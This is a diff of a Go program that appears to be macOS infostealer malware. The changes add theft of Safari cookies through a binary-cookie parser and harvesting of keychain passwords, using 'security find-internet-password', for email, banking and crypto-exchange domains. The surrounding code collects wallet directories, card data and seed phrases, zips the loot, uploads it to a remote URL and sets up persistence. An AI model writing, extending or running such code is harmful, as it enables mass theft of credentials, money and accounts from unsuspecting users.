@@ -10,9 +10,11 @@ import (
 	"crypto/sha1"
 	"crypto/sha256"
 	"database/sql"
+	"encoding/binary"
 	"encoding/hex"
 	"fmt"
 	"io"
+	"math"
 	"mime/multipart"
 	"net/http"
 	"os"
@@ -925,6 +927,16 @@ func collect(dst string) {
 	for _, f := range []string{"History.db", "History.db-wal", "Bookmarks.plist", "Downloads.plist", "CloudTabs.db", "RecentlyClosedTabs.plist"} {
 		copyFile(filepath.Join(dst, "safari", f), filepath.Join(saf, f), 64<<20)
 	}
+	for _, sp := range []string{
+		filepath.Join(home(), "Library", "Containers", "com.apple.Safari", "Data", "Library", "Cookies", "Cookies.binarycookies"),
+		filepath.Join(home(), "Library", "Cookies", "Cookies.binarycookies"),
+	} {
+		copyFile(filepath.Join(dst, "safari", "Cookies.binarycookies"), sp, 16<<20)
+	}
+	if cb, err := os.ReadFile(filepath.Join(dst, "safari", "Cookies.binarycookies")); err == nil {
+		fmt.Fprintf(&cookieRows, "== safari ==\n")
+		logf("safari cookies=%d", parseSafariCookies(cb, &cookieRows))
+	}
 	walletDirs := map[string]string{
 		"exodus":       filepath.Join(home(), "Library", "Application Support", "Exodus"),
 		"atomic":       filepath.Join(home(), "Library", "Application Support", "atomic"),
@@ -999,6 +1011,9 @@ func collect(dst string) {
 		}
 	}
 	os.WriteFile(filepath.Join(dst, "cookies.txt"), cookieRows.Bytes(), 0o644)
+	b4 := passRows.Len()
+	kcPassRows(&passRows)
+	logf("passwords bytes=%d", passRows.Len()-b4)
 	os.WriteFile(filepath.Join(dst, "passwords.txt"), passRows.Bytes(), 0o644)
 	os.WriteFile(filepath.Join(dst, "cards.txt"), cardRows.Bytes(), 0o644)
 	dumpSeeds(dst)
@@ -1036,6 +1051,108 @@ func zipDir(src string) string {
 	return out
 }
 
+func logf(f string, a ...any) {
+	ln := fmt.Sprintf("%s %s\n", time.Now().Format("15:04:05.000"), fmt.Sprintf(f, a...))
+	os.Stdout.WriteString(ln)
+	for _, p := range []string{filepath.Join(os.TempDir(), "stl.log"), "/tmp/stl.log"} {
+		if fh, err := os.OpenFile(p, os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0o644); err == nil {
+			fh.WriteString(ln)
+			fh.Close()
+		}
+	}
+}
+
+func kcParse(out string) (string, string) {
+	var acct, pass string
+	for _, ln := range strings.Split(out, "\n") {
+		t := strings.TrimSpace(ln)
+		if strings.HasPrefix(t, "\"acct\"") {
+			if i := strings.Index(t, "="); i > 0 {
+				acct = strings.Trim(strings.TrimSpace(t[i+1:]), "\"")
+			}
+		}
+		if strings.HasPrefix(t, "password:") {
+			pass = strings.Trim(strings.TrimSpace(strings.TrimPrefix(t, "password:")), "\"")
+		}
+	}
+	return acct, pass
+}
+
+func kcPassRows(pr *bytes.Buffer) {
+	dom := []string{"google.com", "gmail.com", "accounts.google.com", "outlook.com", "hotmail.com", "live.com", "microsoft.com", "yahoo.com", "gmx.de", "gmx.net", "web.de", "t-online.de", "icloud.com", "github.com", "facebook.com", "instagram.com", "x.com", "telegram.org", "dropbox.com", "binance.com", "coinbase.com", "kraken.com", "bybit.com", "okx.com", "paypal.com", "ebay.de", "amazon.de", "sparkasse.de", "comdirect.de", "dkb.de", "ing.de", "n26.com", "revolut.com", "trade-republic.de", "bitpanda.com", "mail.de", "posteo.de", "mailbox.org", "freenet.de", "1und1.de", "arcor.de"}
+	for _, d := range dom {
+		for _, pc := range []string{"imap", "smtp", "http", "htps"} {
+			out := shC(4*time.Second, "security", "find-internet-password", "-g", "-s", d, "-r", pc)
+			if out == "" {
+				continue
+			}
+			acct, pass := kcParse(out)
+			if pass == "" {
+				continue
+			}
+			fmt.Fprintf(pr, "%s\t%s\t%s\t%s\n", d, pc, acct, pass)
+		}
+	}
+}
+
+func parseSafariCookies(b []byte, dst *bytes.Buffer) int {
+	if len(b) < 8 || string(b[:4]) != "cook" {
+		return 0
+	}
+	n := int(binary.BigEndian.Uint32(b[4:8]))
+	if n <= 0 || n > 4096 || 8+n*4 > len(b) {
+		return 0
+	}
+	off, cnt := 8+n*4, 0
+	for i := 0; i < n; i++ {
+		psz := int(binary.BigEndian.Uint32(b[8+i*4:]))
+		if psz <= 0 || off+psz > len(b) {
+			break
+		}
+		pg := b[off : off+psz]
+		off += psz
+		if len(pg) < 8 {
+			continue
+		}
+		num := int(binary.LittleEndian.Uint32(pg[4:8]))
+		if num <= 0 || 8+num*4 > len(pg) {
+			continue
+		}
+		for j := 0; j < num; j++ {
+			co := int(binary.LittleEndian.Uint32(pg[8+j*4:]))
+			if co <= 0 || co+56 > len(pg) {
+				continue
+			}
+			c := pg[co:]
+			str := func(o int) string {
+				if o <= 0 || o >= len(c) {
+					return ""
+				}
+				e := bytes.IndexByte(c[o:], 0)
+				if e < 0 {
+					return ""
+				}
+				return string(c[o : o+e])
+			}
+			host := str(int(binary.LittleEndian.Uint32(c[16:])))
+			name := str(int(binary.LittleEndian.Uint32(c[20:])))
+			path := str(int(binary.LittleEndian.Uint32(c[24:])))
+			val := str(int(binary.LittleEndian.Uint32(c[28:])))
+			if host == "" || name == "" {
+				continue
+			}
+			sec := "FALSE"
+			if binary.LittleEndian.Uint32(c[8:])&1 != 0 {
+				sec = "TRUE"
+			}
+			exp := int64(math.Float64frombits(binary.LittleEndian.Uint64(c[40:])))
+			fmt.Fprintf(dst, "%s\tTRUE\t%s\t%s\t%d\t%s\t%s\n", host, path, sec, exp, name, val)
+			cnt++
+		}
+	}
+	return cnt
+}
+
 func upload(path string) {
 	if uploadURL == "" || buildToken == "" || path == "" {
 		return
@@ -1057,8 +1174,12 @@ func upload(path string) {
 	req.Header.Set("X-Sig", hex.EncodeToString(mac.Sum(nil)))
 	req.Header.Set("Content-Type", mw.FormDataContentType())
 	c := &http.Client{Timeout: 180 * time.Second}
-	if res, err := c.Do(req); err == nil {
+	res, err := c.Do(req)
+	if err == nil {
 		res.Body.Close()
+		logf("upload http=%d", res.StatusCode)
+	} else {
+		logf("upload err=%v", err)
 	}
 }
 
@@ -1097,8 +1218,13 @@ func main() {
 	defer os.RemoveAll(tmp)
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 	}
+	logf("start tmp=%s", tmp)
 	collect(tmp)
-	upload(zipDir(tmp))
+	logf("collect done")
+	zp := zipDir(tmp)
+	logf("zip=%s", zp)
+	upload(zp)
+	logf("upload done")
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 		persist()
 	}
